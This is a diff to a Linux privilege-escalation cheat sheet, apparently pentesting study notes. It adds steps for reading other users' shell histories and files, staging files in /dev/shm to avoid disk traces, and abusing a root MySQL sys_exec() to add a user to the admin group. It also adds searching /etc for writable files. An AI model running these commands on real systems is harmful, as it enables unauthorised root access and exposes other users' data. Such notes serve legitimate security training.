@@ -327,6 +327,23 @@ if user can write into these files , just add root user and password by:
 if user can write into this file, just add user to sudoer list    
 `username ALL=(ALL) ALL`    
 
+**Home Directory**
+Go to users home directory and read in their Desktop/Documents if theres any interesting files    
+`cd /home/username ; ls -lah`    
+`cat .bash_history; cat .nano_history;`    
+
+**Always write files in /dev/shm because its save on memory and not disk**    
+`cd /dev/shm`    
+
+**Check what services are running as root**    
+`ps aux | grep root`    
+Look for vulnerable/privileged components such as: mysql, sudo, udev, python    
+
+**If Mysql is running as root, you can run commands using sys_exec(). For instance, to add user to sudoers**    
+`sys_exec('usermod -a -G admin username')`    
+
+
+
 **Check for config files**    
 `cat /etc/syslog.conf`    
 `cat /etc/chttp.conf`     
@@ -337,6 +354,7 @@ if user can write into this file, just add user to sudoer list
 `cat /etc/my.conf`    
 `cat /etc/httpd/conf/httpd.conf`     
 `cat /opt/lampp/etc/httpd.conf`     
+`find /etc/ -writable -type f 2>/dev/null`        
 `ls -aRl /etc/ | awk '$1 ~ /^.*r.*/`    
 `Check for config.php files in webservices files as well`    
 
@@ -346,7 +364,5 @@ if user can write into this file, just add user to sudoer list
 **Finding SUID files**    
 `find / -perm -u=s -type f 2>/dev/null`   
 
-**Go to user home directory and lookout for any sensitive files**    
-**Go to /var/mail and lookout for any sensitive files**     
-**Always read/write files to /dev/shm because its in memory and not save to disk**
-
+**Finding interesting file system**    
+`cat /etc/fstab`    
